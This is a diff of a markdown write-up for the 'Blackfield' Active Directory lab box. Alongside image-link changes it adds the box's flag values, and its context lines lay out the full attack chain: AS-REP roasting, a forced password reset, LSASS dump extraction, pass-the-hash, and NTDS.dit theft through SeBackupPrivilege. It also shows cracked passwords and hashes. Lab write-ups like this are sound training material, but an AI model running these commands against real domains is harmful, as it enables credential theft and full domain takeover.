@@ -53,7 +53,8 @@ Blackfield is a hard-rated Active Directory box chaining five distinct technique
 nmap -sC -sV -sS -A -T5 -p- -Pn 10.129.229.17
 ```
 
-![Nmap Scan Results](screenshots/01_nmap_scan.png)
+<img width="1342" height="774" alt="image" src="https://github.com/user-attachments/assets/1046f00b-c000-4c78-aed1-cc7a985fe7bc" />
+
 
 The scan identifies a **Domain Controller** for `blackfield.local` — DNS, Kerberos, SMB, LDAP, and WinRM are exposed. Add the domain to `/etc/hosts`:
 
@@ -71,7 +72,8 @@ echo "10.129.229.17 blackfield.local" | sudo tee -a /etc/hosts
 smbclient -L 10.129.229.17
 ```
 
-![SMB Share Listing](screenshots/02_smbclient_list.png)
+<img width="719" height="323" alt="image" src="https://github.com/user-attachments/assets/9d4bf842-017d-4a4c-9566-4e3716ebe882" />
+
 
 A non-default share, **`profiles$`**, is readable anonymously:
 
@@ -79,7 +81,8 @@ A non-default share, **`profiles$`**, is readable anonymously:
 smbclient //10.129.229.17/profiles$
 ```
 
-![profiles$ Share](screenshots/03_profiles_share.png)
+<img width="782" height="383" alt="image" src="https://github.com/user-attachments/assets/e6ed18e1-b747-4edb-b3c7-6fcc44390180" />
+
 
 > **🎯 Key Finding:** The `profiles$` share contains one directory per domain user. Listing it yields a complete **username list** — the raw material for Kerberos attacks. Save the names to `blackuser.txt`.
 
@@ -94,7 +97,8 @@ impacket-GetNPUsers -dc-ip 10.129.229.17 blackfield.local/ -usersfile blackuser.
 grep -v 'Client not found in kerberos database' result.txt
 ```
 
-![GetNPUsers AS-REP](screenshots/04_getnpusers.png)
+<img width="1715" height="153" alt="image" src="https://github.com/user-attachments/assets/ed42ff26-cb4e-4688-ab2c-08ea93ba0f29" />
+
 
 The **`support`** account has no pre-authentication set, yielding a `$krb5asrep$` hash. Crack it offline with John:
 
@@ -102,7 +106,8 @@ The **`support`** account has no pre-authentication set, yielding a `$krb5asrep$
 john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt
 ```
 
-![John Crack](screenshots/05_john_crack.png)
+<img width="1098" height="262" alt="image" src="https://github.com/user-attachments/assets/51912177-de6b-43fc-9058-e076dc53a705" />
+
 
 ```
 support : #00^BlackKnight
@@ -118,7 +123,8 @@ support : #00^BlackKnight
 rpcclient -U support%#00^BlackKnight 10.129.229.17
 ```
 
-![rpcclient Enumeration](screenshots/06_rpcclient.png)
+<img width="575" height="249" alt="image" src="https://github.com/user-attachments/assets/77fb17d5-4142-4127-ac7e-ef3f4297d6ca" />
+
 
 ### Map the Domain with BloodHound
 
@@ -126,11 +132,13 @@ rpcclient -U support%#00^BlackKnight 10.129.229.17
 bloodhound-python -u support -p '#00^BlackKnight' -d blackfield.local -ns 10.129.229.17 -c all
 ```
 
-![BloodHound Collection](screenshots/07_bloodhound.png)
+<img width="750" height="170" alt="image" src="https://github.com/user-attachments/assets/c7a183f3-03bc-4830-a520-596dda946ee9" />
+
 
 Reviewing `support`'s **First Degree Object Control** in BloodHound reveals a powerful ACL: `support` holds **ForceChangePassword** over the **`audit2020`** account.
 
-![BloodHound ForceChangePassword](screenshots/08_forcechangepassword.png)
+<img width="1522" height="522" alt="image" src="https://github.com/user-attachments/assets/7e24d436-5979-4337-9f70-c74ceff9ea17" />
+
 
 > **🎯 Finding:** `support` can reset `audit2020`'s password without knowing the current one — a direct account takeover primitive exposed by a misconfigured ACL.
 
@@ -145,7 +153,8 @@ rpcclient -U support%#00^BlackKnight 10.129.229.17
 rpcclient $> setuserinfo2 audit2020 23 'Password@1'
 ```
 
-![setuserinfo2 audit2020](screenshots/09_setuserinfo2.png)
+<img width="512" height="63" alt="image" src="https://github.com/user-attachments/assets/a7d36549-5201-4642-bfdc-1780d158ac81" />
+
 
 > **🎯 Finding:** `setuserinfo2 ... 23` sets a new NT password hash for the target. The attacker now controls `audit2020` with a known password.
 
@@ -159,7 +168,8 @@ With `audit2020`'s new credentials, a previously inaccessible **`forensic`** sha
 smbclient -U 'audit2020' //10.129.229.17/forensic
 ```
 
-![forensic Share](screenshots/10_forensic_share.png)
+<img width="1076" height="693" alt="image" src="https://github.com/user-attachments/assets/dd334a06-7f3a-4570-9756-00f2c3bae5a0" />
+
 
 Inside `memory_analysis` sits **`lsass.zip`** — a compressed LSASS process memory dump. Download and extract it:
 
@@ -170,8 +180,10 @@ smb: \memory_analysis\> get lsass.zip
 # locally
 unzip lsass.zip      # -> lsass.DMP
 ```
+<img width="1589" height="415" alt="image" src="https://github.com/user-attachments/assets/e727ffd6-0313-447d-b991-dffeb8e2c3ab" />
 
-![lsass.zip Download](screenshots/11_lsass_download.png)
+<img width="537" height="553" alt="image" src="https://github.com/user-attachments/assets/a88379c9-0dc0-4819-ad05-9377623865d3" />
+
 
 ### Extract Credentials from the Dump
 
@@ -187,7 +199,8 @@ mimikatz # sekurlsa::logonpasswords
 pypykatz lsa minidump lsass.DMP
 ```
 
-![mimikatz LSASS Extraction](screenshots/12_mimikatz.png)
+<img width="537" height="553" alt="image" src="https://github.com/user-attachments/assets/1b49be99-11b0-4090-ab24-d9c91f2e901b" />
+
 
 The dump yields the NT hash for **`svc_backup`**:
 
@@ -205,7 +218,8 @@ No cracking needed — replay the NT hash directly over WinRM:
 evil-winrm -i 10.129.229.17 -u svc_backup -H 9658d1d1dcd9250115e2205d9f48400d
 ```
 
-![Evil-WinRM Pass-the-Hash](screenshots/13_evilwinrm_svcbackup.png)
+<img width="1139" height="264" alt="image" src="https://github.com/user-attachments/assets/52cfb08f-1b10-4783-92d4-0b3038aef21d" />
+
 
 ### User Flag
 
@@ -213,10 +227,11 @@ evil-winrm -i 10.129.229.17 -u svc_backup -H 9658d1d1dcd9250115e2205d9f48400d
 C:\Users\svc_backup\Desktop> type user.txt
 ```
 
-![User Flag](screenshots/14_user_flag.png)
+<img width="721" height="258" alt="image" src="https://github.com/user-attachments/assets/34755ebb-1be2-438a-ac68-db1d62951c74" />
+
 
 ```
-user.txt: <paste value from your screenshot>
+user.txt: 3920bb317a0bef51027e2852be64b543
 ```
 
 > **Note:** the flag value is in your screenshots rather than the exported text — drop the exact string in here before publishing.
@@ -231,7 +246,8 @@ Enumerating `svc_backup` shows membership in the **Backup Operators** group, whi
 whoami /priv    # SeBackupPrivilege: Enabled
 ```
 
-![SeBackupPrivilege](screenshots/15_sebackupprivilege.png)
+<img width="722" height="262" alt="image" src="https://github.com/user-attachments/assets/90cc32b8-2122-42c4-bd01-6b33ac8e6d56" />
+
 
 ### Step 1 — Shadow-copy the system drive
 
@@ -247,10 +263,13 @@ expose %raj% z:
 Run it on the target:
 
 ```powershell
-diskshadow /s raj.dsh
+diskshadow /s tanvir.dsh
 ```
 
-![diskshadow Shadow Copy](screenshots/16_diskshadow.png)
+<img width="338" height="168" alt="image" src="https://github.com/user-attachments/assets/705f1e85-6715-4de5-90f3-1fa56f3ee75d" />
+
+<img width="879" height="738" alt="image" src="https://github.com/user-attachments/assets/6490c472-a0ff-4bd3-81df-673072b83bd7" />
+
 
 ### Step 2 — Copy NTDS.dit from the shadow copy
 
@@ -260,7 +279,8 @@ Use `robocopy` with backup mode (`/b`), which leverages SeBackupPrivilege to rea
 robocopy /b z:\windows\ntds . ntds.dit
 ```
 
-![robocopy NTDS.dit](screenshots/17_robocopy_ntds.png)
+<img width="879" height="738" alt="image" src="https://github.com/user-attachments/assets/4acc0f46-fa93-4306-b924-17515b4a77e3" />
+
 
 ### Step 3 — Save the SYSTEM registry hive
 
@@ -270,7 +290,8 @@ The SYSTEM hive holds the boot key needed to decrypt `NTDS.dit`:
 reg save hklm\system C:\tmp\system
 ```
 
-![reg save SYSTEM](screenshots/18_reg_save.png)
+<img width="877" height="385" alt="image" src="https://github.com/user-attachments/assets/5c1031bb-aa4d-4dc2-9f41-b5df677fa303" />
+
 
 ### Step 4 — Exfiltrate both files
 
@@ -280,7 +301,9 @@ download ntds.dit
 download system
 ```
 
-![Download NTDS and SYSTEM](screenshots/19_download.png)
+<img width="877" height="385" alt="image" src="https://github.com/user-attachments/assets/b5329a1d-a03b-4b9c-a21e-85f4ad2f02d0" />
+<img width="460" height="754" alt="image" src="https://github.com/user-attachments/assets/df891faa-0455-443e-805b-46b95900e4f5" />
+
 
 ---
 
@@ -292,7 +315,8 @@ With `ntds.dit` and the SYSTEM hive local, dump every domain hash offline with `
 impacket-secretsdump -ntds ntds.dit -system system LOCAL
 ```
 
-![secretsdump Hash Dump](screenshots/20_secretsdump.png)
+<img width="788" height="309" alt="image" src="https://github.com/user-attachments/assets/f2652997-56f8-4a6c-aebb-22012b871769" />
+
 
 The Administrator NT hash is recovered:
 
@@ -306,7 +330,8 @@ Replay it over WinRM for a Domain Admin shell (pass-the-hash):
 evil-winrm -i 10.129.229.17 -u administrator -H 184fb5e5178480be64824d4cd53b99ee
 ```
 
-![Evil-WinRM as Administrator](screenshots/21_evilwinrm_admin.png)
+<img width="1136" height="214" alt="image" src="https://github.com/user-attachments/assets/7f7161d4-ec23-45eb-a17a-570c2c06649b" />
+
 
 > **🏆 Full domain compromise** — Administrator on the Domain Controller.
 
@@ -318,12 +343,13 @@ evil-winrm -i 10.129.229.17 -u administrator -H 184fb5e5178480be64824d4cd53b99ee
 C:\Users\Administrator\Desktop> type root.txt
 ```
 
-![Root Flag](screenshots/22_root_flag.png)
+<img width="775" height="261" alt="image" src="https://github.com/user-attachments/assets/35dc9585-b723-4f89-9a93-21343902c965" />
+
 
 | Flag | Location | Value |
 |------|----------|-------|
-| **user.txt** | `C:\Users\svc_backup\Desktop\user.txt` | *(paste from your screenshot)* |
-| **root.txt** | `C:\Users\Administrator\Desktop\root.txt` | *(paste from your screenshot)* |
+| **user.txt** | `C:\Users\svc_backup\Desktop\user.txt` | *(3920bb317a0bef51027e2852be64b543)* |
+| **root.txt** | `C:\Users\Administrator\Desktop\root.txt` | *(4375a629c7c67c8e29db269060c955cb)* |
 
 > **Note:** both flag values are in your screenshots rather than the exported text — fill them in from your own captures before publishing.
 
